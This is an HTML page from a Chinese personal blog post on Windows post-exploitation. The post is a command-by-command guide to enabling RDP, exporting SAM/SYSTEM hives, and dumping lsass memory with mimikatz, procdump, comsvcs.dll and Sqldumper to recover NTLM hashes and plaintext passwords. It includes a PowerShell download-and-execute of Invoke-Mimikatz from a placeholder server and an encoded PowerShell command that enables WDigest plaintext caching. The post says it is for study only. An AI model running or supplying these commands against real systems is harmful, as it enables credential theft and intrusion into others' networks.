@@ -1,0 +1,717 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>后渗透获取系统hash明文 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="内网渗透,域渗透,域渗透,哈希," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>后渗透获取系统hash明文</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2020-11-25
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+            内网渗透
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="后渗透获取系统hash明文"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <h3 id="一-查看服务器远程端口方法"><a href="#一-查看服务器远程端口方法" class="headerlink" title="一.查看服务器远程端口方法"></a>一.查看服务器远程端口方法</h3><h4 id="通过进程PID查询端口："><a href="#通过进程PID查询端口：" class="headerlink" title="通过进程PID查询端口："></a>通过进程PID查询端口：</h4><p>1.命令 tasklist &#x2F;svc 列出 所有进程信息，找到进程服务名为TermService的进程id。<br>tasklist &#x2F;svc<br>2，得到进程pid 2088 ，再通过查看端口开放信息与管道符过滤 ： netstat -ano | find “进程id名” 找到端口</p>
+<p><img src="/images/notes/057/image-20201125014541000.png" alt="image-20201125014541000"></p>
+<p><img src="/images/notes/057/image-20201125014541001.png" alt="image-20201125014541001"></p>
+<h4 id="通过注册表查询远程服务端口："><a href="#通过注册表查询远程服务端口：" class="headerlink" title="通过注册表查询远程服务端口："></a>通过注册表查询远程服务端口：</h4><p>1.cmd执行 ：reg query “HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp” &#x2F;v “PortNumber”<br>得到十六进制：0xd3d</p>
+<p><img src="/images/notes/057/image-20201125014541002.png" alt="image-20201125014541002"></p>
+<p>2.使用计算机自动转换为十进制，得到3389</p>
+<p><img src="/images/notes/057/image-20201125014541003.jpg" alt="image-20201125014541003"></p>
+<h4 id="通过注册表开启远程终端服务3389-命令"><a href="#通过注册表开启远程终端服务3389-命令" class="headerlink" title="通过注册表开启远程终端服务3389 命令"></a>通过注册表开启远程终端服务3389 命令</h4><ol>
+<li>netstat -ano 查看没有开启默认3389端口。</li>
+</ol>
+<p><img src="/images/notes/057/image-20201125014541004.png" alt="image-20201125014541004"></p>
+<p>2.cmd通过注册表开启：REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal” “Server &#x2F;v fDenyTSConnections &#x2F;t REG_DWORD &#x2F;d 00000000 &#x2F;f<br>在开启3389后，在某些情况下，3389防火墙并没有开启允许，<br>允许3389端口通过<br><code>netsh advfirewall firewall add rule name=&quot;Remote Desktop&quot; protocol=TCP dir=in localport=3389 action=allow</code><br>再次查看已开启</p>
+<p><img src="/images/notes/057/image-20201125014541005.png" alt="image-20201125014541005"></p>
+<p>3.关闭远程终端服务3389 命令：REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal” “Server &#x2F;v fDenyTSConnections &#x2F;t REG_DWORD &#x2F;d 11111111 &#x2F;f</p>
+<p><img src="/images/notes/057/image-20201125014541006.png" alt="image-20201125014541006"></p>
+<h3 id="二，获取管理员明文密码"><a href="#二，获取管理员明文密码" class="headerlink" title="二，获取管理员明文密码"></a>二，获取管理员明文密码</h3><h4 id="1-可以直接从内存中读取到明文密码的系统"><a href="#1-可以直接从内存中读取到明文密码的系统" class="headerlink" title="1.可以直接从内存中读取到明文密码的系统"></a>1.可以直接从内存中读取到明文密码的系统</h4><p>windows 2000（5.0），windows xp（5.1），windows2003（5.2），windows7（6.0），windows2008（6.1）<br>读取系统明文注意事项：</p>
+<ol>
+<li>用户登陆过该系统</li>
+<li>登陆后未被重启过</li>
+</ol>
+<h4 id="注册表导出Hash解密"><a href="#注册表导出Hash解密" class="headerlink" title="注册表导出Hash解密"></a>注册表导出Hash解密</h4><p>reg save hklm\samC:\Windows\Temp\ver\sam.hiv<br>reg save hklm\systemC:\Windows\Temp\ver\sys.hiv</p>
+<ol>
+<li>导出第一个文件sam：reg save hklm\sam C:\dump\sam.hiv（导出命令 + 导出路径）</li>
+<li>导出第二个文件sys:reg save hklm\system C:\dump\sys.hiv</li>
+</ol>
+<p><img src="/images/notes/057/image-20201125014541007.png" alt="image-20201125014541007"></p>
+<p>3.使用MImikatz 工具读取hash或者明文 把sam.hiv 文件和sys.hiv文件分别放到与mimikatz同文件夹下：</p>
+<p><img src="/images/notes/057/image-20201125014541008.jpg" alt="image-20201125014541008"></p>
+<p>4.运行mimikatz，输入log，输出到log文件<br>再执行命令：lsadump::sam &#x2F;sam:Sam.hiv &#x2F;system:Sys.hiv</p>
+<p><img src="/images/notes/057/image-20201125014541009.png" alt="image-20201125014541009"></p>
+<h4 id="5-再复制-Hash-NTLM-解密，解密站点：www-cmd5-com-，https-www-objectif-securite-ch-ophcrack"><a href="#5-再复制-Hash-NTLM-解密，解密站点：www-cmd5-com-，https-www-objectif-securite-ch-ophcrack" class="headerlink" title="5.再复制 Hash NTLM 解密，解密站点：www.cmd5.com ，https://www.objectif-securite.ch/ophcrack"></a>5.再复制 Hash NTLM 解密，解密站点：<a target="_blank" rel="noopener" href="http://www.cmd5.com/">www.cmd5.com</a> ，<a target="_blank" rel="noopener" href="https://www.objectif-securite.ch/ophcrack">https://www.objectif-securite.ch/ophcrack</a></h4><h4 id="procdump-工具获取内存文件"><a href="#procdump-工具获取内存文件" class="headerlink" title="procdump 工具获取内存文件"></a>procdump 工具获取内存文件</h4><p>上传procdump到目标系统。</p>
+<h4 id="1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp"><a href="#1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp" class="headerlink" title="1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp"></a>1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp</h4><p><img src="/images/notes/057/image-20201125014541010.png" alt="image-20201125014541010"></p>
+<p>2.把lsass.dmp 放到同mimikatz文件夹内再使用MImikatz 工具读取lsass.dmp：<br>先保存到log再执行：<br>sekurlsa::minidump lsass.dmp<br>sekurlsa::logonPasswords full<br>3.查看mimikatz_log 可得到Hash NTLM</p>
+<p><img src="/images/notes/057/image-20201125014541011.png" alt="image-20201125014541011"></p>
+<p><img src="/images/notes/057/image-20201125014541012.png" alt="image-20201125014541012"></p>
+<h4 id="任务管理器导出内存hash文件"><a href="#任务管理器导出内存hash文件" class="headerlink" title="任务管理器导出内存hash文件"></a>任务管理器导出内存hash文件</h4><p>1.打开在任务管理器，在详细信息那一项，找到lsass.exe进程，右键选择创建存储文件</p>
+<p><img src="/images/notes/057/image-20201125014541013.jpg" alt="image-20201125014541013"></p>
+<p>2.把lsass.dmp 放到同mimikatz文件夹内再使用MImikatz 工具读取lsass.dmp：sekurlsa::minidump lsass.dmp<br>sekurlsa::logonPasswords full</p>
+<p><img src="/images/notes/057/image-20201125014541014.png" alt="image-20201125014541014"></p>
+<h4 id="Powershell-Mimikatz-内存读取"><a href="#Powershell-Mimikatz-内存读取" class="headerlink" title="Powershell + Mimikatz 内存读取"></a>Powershell + Mimikatz 内存读取</h4><p>1.powershell “IEX (New-Object Net.WebClient).DownloadString(‘服务器地址&#x2F;Invoke-Mimikatz.ps1’); Invoke-Mimikatz”</p>
+<h4 id="Mimikatz-直接读取hash或者明文"><a href="#Mimikatz-直接读取hash或者明文" class="headerlink" title="Mimikatz 直接读取hash或者明文"></a>Mimikatz 直接读取hash或者明文</h4><p>1.上传mimikatz到目标系统运行保存到文件：log<br>2.执行命令: privilege::debug<br>3.执行命令：sekurlsa::logonpasswords</p>
+<p><img src="/images/notes/057/image-20201125014541015.png" alt="image-20201125014541015"></p>
+<h4 id="修改注册表，让重启管理员重新输入密码，读取密码明文（6-1以上版本）"><a href="#修改注册表，让重启管理员重新输入密码，读取密码明文（6-1以上版本）" class="headerlink" title="修改注册表，让重启管理员重新输入密码，读取密码明文（6.1以上版本）"></a>修改注册表，让重启管理员重新输入密码，读取密码明文（6.1以上版本）</h4><p>1.修改注册表命令<br>Powershell -ENC dAByAHkAIAB7ACAATgBlAHcALQBJAHQAZQBtAFAAcgBvAHAAZQByAHQAeQAgAC0AUABhAHQAaAAgAEgASwBMAE0AOgBcAFMAWQBTAFQARQBNAFwAQwB1AHIAcgBlAG4AdABDAG8AbgB0AHIAbwBsAFMAZQB0AFwAQwBvAG4AdAByAG8AbABcAFMAZQBjAHUAcgBpAHQAeQBQAHIAbwB2AGkAZABlAHIAcwBcAFcARABpAGcAZQBzAHQAIAAtAE4AYQBtAGUAIABVAHMAZQBMAG8AZwBvAG4AQwByAGUAZABlAG4AdABpAGEAbAAgAC0AVAB5AHAAZQAgAEQAVwBPAFIARAAgAC0AVgBhAGwAdQBlACAAMQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwB0AG8AcAAgAH0AYwBhAHQAYwBoACAAewAgAH0A<br>打开cmd 复制执行：</p>
+<p><img src="/images/notes/057/image-20201125014541016.png" alt="image-20201125014541016"></p>
+<p>2.重启或者注销后重新登陆输入密码，可以直接读取到登陆用户的明文密码<br>注销之后再次使用mimikatz读取<br>查看mimikatz_log,得到明文Sqldumper.exe dump lsass内存在安装有sql server 数据库的主机上，可以利用sql server自带的工具进行dump lsass内存版本：SQL Server 2019、SQL Server 2017、SQL Server 2016、SQL Server 2014、SQL Server 2012、SQL Server 2008、SQL Server 2005微软资料：<a target="_blank" rel="noopener" href="https://docs.microsoft.com/zh-CN/troubleshoot/sql/tools/use-sqldumper-generate-dump-file%E8%B7%AF%E5%BE%84">https://docs.microsoft.com/zh-CN/troubleshoot/sql/tools/use-sqldumper-generate-dump-file路径</a></p>
+<p><img src="/images/notes/057/image-20201125014541017.png" alt="image-20201125014541017"></p>
+<p><img src="/images/notes/057/image-20201125014541018.png" alt="image-20201125014541018"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">例如sql server 2008 </span><br><span class="line">C:\Program Files\Microsoft SQL Server\100\Shared</span><br><span class="line"></span><br><span class="line">版本对应的文件夹</span><br><span class="line">    150 for SQL Server 2019</span><br><span class="line">    140 for SQL Server 2017</span><br><span class="line">    130 for SQL Server 2016</span><br><span class="line">    120 for SQL Server 2014</span><br><span class="line">    110 for SQL Server 2012</span><br><span class="line">    2008 年 100 SQL Server 100</span><br><span class="line">    90 for SQL Server 2005</span><br><span class="line"></span><br><span class="line">dump 命令:</span><br><span class="line">Sqldumper.exe [lsass进程id] 0 0x01100</span><br><span class="line"></span><br><span class="line">会在同Sqldumper.exe 目录下生成dmpm文件</span><br><span class="line"></span><br><span class="line">sekurlsa::minidump 生成的文件.dmpm</span><br><span class="line">sekurlsa::logonPasswords full</span><br></pre></td></tr></table></figure>
+
+<h4 id="利用系统自带dll内置的函数-dump-lsass进程内存"><a href="#利用系统自带dll内置的函数-dump-lsass进程内存" class="headerlink" title="利用系统自带dll内置的函数 dump lsass进程内存"></a>利用系统自带dll内置的函数 dump lsass进程内存</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">#好处可以再命令行进行操作并且不需要上传另外的文件，系统自带dll dump</span><br><span class="line">进程id：500</span><br><span class="line">powershell -c &quot;rundll32 C:\windows\system32\comsvcs.dll, MiniDump 500 C:\lsass.dmp full&quot;</span><br></pre></td></tr></table></figure>
+
+<h5 id="Microsoft-Visual-Studio-dump-内存"><a href="#Microsoft-Visual-Studio-dump-内存" class="headerlink" title="Microsoft Visual Studio dump 内存"></a><code>Microsoft Visual Studio dump 内存</code></h5><p><code>C:\Program Files (x86)\Microsoft Visual Studio\Installer\Feedback\</code>dump64.exe<br>dump64.exe lsasspid lsass.dmp</p>
+<h4 id="其他，钓鱼，诱导用户输入密码"><a href="#其他，钓鱼，诱导用户输入密码" class="headerlink" title="其他，钓鱼，诱导用户输入密码"></a>其他，钓鱼，诱导用户输入密码</h4>
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2020/11/25/%E5%90%8E%E6%B8%97%E9%80%8F%E8%8E%B7%E5%8F%96%E7%B3%BB%E7%BB%9Fhash%E6%98%8E%E6%96%87/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+              #域渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%93%88%E5%B8%8C/">
+              #哈希
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2020/08/10/ctf%E8%AE%B0%E5%BD%95-base64%E7%AE%80%E5%8D%95%E8%A7%A3%E5%AF%86%E9%A2%98/" target="_self">ctf记录-base64简单解密题</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2020/11/25/%E5%90%8E%E6%B8%97%E9%80%8F%E8%93%9D%E7%BA%A2%E9%98%9F/" target="_self">后渗透蓝红队</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
